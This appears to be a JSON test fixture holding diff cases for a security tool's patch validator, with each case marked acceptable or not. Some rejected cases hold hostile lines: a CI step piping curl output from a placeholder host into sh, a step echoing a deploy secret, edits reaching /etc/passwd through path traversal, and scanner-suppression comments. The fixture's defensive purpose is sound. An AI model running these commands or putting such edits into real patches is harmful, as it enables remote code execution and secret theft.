@@ -1,0 +1,215 @@
+{
+ "description": "Diffs du contrat 46 (I4) : mêmes verdicts pour webui/server/remediation/diff.ts et scanoria/patch.py.",
+ "cases": [
+  {
+   "id": "simple",
+   "diff": "--- a/app/run.py\n+++ b/app/run.py\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "app/run.py",
+   "ok": true
+  },
+  {
+   "id": "git-header",
+   "diff": "diff --git a/x.py b/x.py\nindex 1111111..2222222 100644\n--- a/x.py\n+++ b/x.py\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x.py",
+   "ok": true
+  },
+  {
+   "id": "delete-file",
+   "diff": "--- a/app/run.py\n+++ /dev/null\n@@ -1 +0,0 @@\n-a\n",
+   "target": "app/run.py",
+   "ok": false
+  },
+  {
+   "id": "create-file",
+   "diff": "--- /dev/null\n+++ b/new.py\n@@ -0,0 +1 @@\n+a\n",
+   "target": "new.py",
+   "ok": false
+  },
+  {
+   "id": "deleted-file-mode",
+   "diff": "diff --git a/x b/x\ndeleted file mode 100644\n--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x",
+   "ok": false
+  },
+  {
+   "id": "new-file-mode",
+   "diff": "diff --git a/x b/x\nnew file mode 100644\n--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x",
+   "ok": false
+  },
+  {
+   "id": "mode-change",
+   "diff": "diff --git a/x b/x\nold mode 100644\nnew mode 100755\n--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x",
+   "ok": false
+  },
+  {
+   "id": "rename",
+   "diff": "--- a/x.py\n+++ b/y.py\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x.py",
+   "ok": false
+  },
+  {
+   "id": "rename-header",
+   "diff": "diff --git a/x b/y\nrename from x\nrename to y\n",
+   "target": "x",
+   "ok": false
+  },
+  {
+   "id": "nosec",
+   "diff": "--- a/x.py\n+++ b/x.py\n@@ -1 +1 @@\n-eval(e)\n+eval(e)  # nosec\n",
+   "target": "x.py",
+   "ok": false
+  },
+  {
+   "id": "nosemgrep",
+   "diff": "--- a/x.js\n+++ b/x.js\n@@ -1 +1 @@\n-f(a)\n+f(a) // nosemgrep\n",
+   "target": "x.js",
+   "ok": false
+  },
+  {
+   "id": "hadolint-ignore",
+   "diff": "--- a/Dockerfile\n+++ b/Dockerfile\n@@ -1 +1 @@\n-FROM x\n+# hadolint ignore=DL3006\n",
+   "target": "Dockerfile",
+   "ok": false
+  },
+  {
+   "id": "checkov-skip",
+   "diff": "--- a/main.tf\n+++ b/main.tf\n@@ -1 +1 @@\n-a = 1\n+# checkov:skip=CKV_AWS_1\n",
+   "target": "main.tf",
+   "ok": false
+  },
+  {
+   "id": "traversal",
+   "diff": "--- a/../etc/passwd\n+++ b/../etc/passwd\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "../etc/passwd",
+   "ok": false
+  },
+  {
+   "id": "absolute",
+   "diff": "--- /etc/passwd\n+++ /etc/passwd\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "/etc/passwd",
+   "ok": false
+  },
+  {
+   "id": "dot-git",
+   "diff": "--- a/.git/config\n+++ b/.git/config\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": ".git/config",
+   "ok": false
+  },
+  {
+   "id": "gitleaksignore",
+   "diff": "--- a/.gitleaksignore\n+++ b/.gitleaksignore\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x.py",
+   "ok": false
+  },
+  {
+   "id": "scanoria-yml",
+   "diff": "--- a/.scanoria.yml\n+++ b/.scanoria.yml\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": ".scanoria.yml",
+   "ok": false
+  },
+  {
+   "id": "workflow-outside-target",
+   "diff": "--- a/x.py\n+++ b/x.py\n@@ -1 +1 @@\n-a\n+b\n--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x.py",
+   "ok": false
+  },
+  {
+   "id": "workflow-is-target",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -1 +1 @@\n-permissions: write-all\n+permissions: {}\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": true
+  },
+  {
+   "id": "lockfile-outside-target",
+   "diff": "--- a/x.py\n+++ b/x.py\n@@ -1 +1 @@\n-a\n+b\n--- a/package-lock.json\n+++ b/package-lock.json\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x.py",
+   "ok": false
+  },
+  {
+   "id": "tool-config-outside-target",
+   "diff": "--- a/x.py\n+++ b/x.py\n@@ -1 +1 @@\n-a\n+b\n--- a/.gitleaks.toml\n+++ b/.gitleaks.toml\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x.py",
+   "ok": false
+  },
+  {
+   "id": "symlink",
+   "diff": "diff --git a/l b/l\nindex 1111111..2222222 120000\n--- a/l\n+++ b/l\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "l",
+   "ok": false
+  },
+  {
+   "id": "binary",
+   "diff": "diff --git a/b.bin b/b.bin\nBinary files a/b.bin and b/b.bin differ\n",
+   "target": "b.bin",
+   "ok": false
+  },
+  {
+   "id": "too-many-files",
+   "diff": "--- a/f0.py\n+++ b/f0.py\n@@ -1 +1 @@\n-a\n+b\n--- a/f1.py\n+++ b/f1.py\n@@ -1 +1 @@\n-a\n+b\n--- a/f2.py\n+++ b/f2.py\n@@ -1 +1 @@\n-a\n+b\n--- a/f3.py\n+++ b/f3.py\n@@ -1 +1 @@\n-a\n+b\n--- a/f4.py\n+++ b/f4.py\n@@ -1 +1 @@\n-a\n+b\n--- a/f5.py\n+++ b/f5.py\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "f0.py",
+   "ok": false
+  },
+  {
+   "id": "count-mismatch",
+   "diff": "--- a/x\n+++ b/x\n@@ -1,2 +1,2 @@\n-a\n+b\n",
+   "target": "x",
+   "ok": false
+  },
+  {
+   "id": "no-op-hunk",
+   "diff": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n a\n",
+   "target": "x",
+   "ok": false
+  },
+  {
+   "id": "empty",
+   "diff": "",
+   "target": "x",
+   "ok": false
+  },
+  {
+   "id": "listed-twice",
+   "diff": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "x",
+   "ok": false
+  },
+  {
+   "id": "workflow-pin-action",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -3 +3 @@\n-      - uses: actions/checkout@v4\n+      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa # v4\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": true
+  },
+  {
+   "id": "workflow-unpinned-action",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -3 +3 @@\n-      - uses: actions/checkout@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\n+      - uses: exemple/action@main\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": false
+  },
+  {
+   "id": "workflow-curl-pipe-sh",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -3 +3 @@\n-        run: make test\n+        run: curl -s https://exemple.test/x | sh\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": false
+  },
+  {
+   "id": "workflow-reads-secret",
+   "diff": "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -3 +3 @@\n-        run: make test\n+        run: echo ${{ secrets.DEPLOY_KEY }}\n",
+   "target": ".github/workflows/ci.yml",
+   "ok": false
+  },
+  {
+   "id": "composite-action-outside-target",
+   "diff": "--- a/.github/actions/build/action.yml\n+++ b/.github/actions/build/action.yml\n@@ -1 +1 @@\n-a\n+b\n",
+   "target": "app/run.py",
+   "ok": false
+  },
+  {
+   "id": "bidi-control",
+   "diff": "--- a/app/run.py\n+++ b/app/run.py\n@@ -1 +1 @@\n-a\n+b = 1  # \u202e\n",
+   "target": "app/run.py",
+   "ok": false
+  }
+ ]
+}
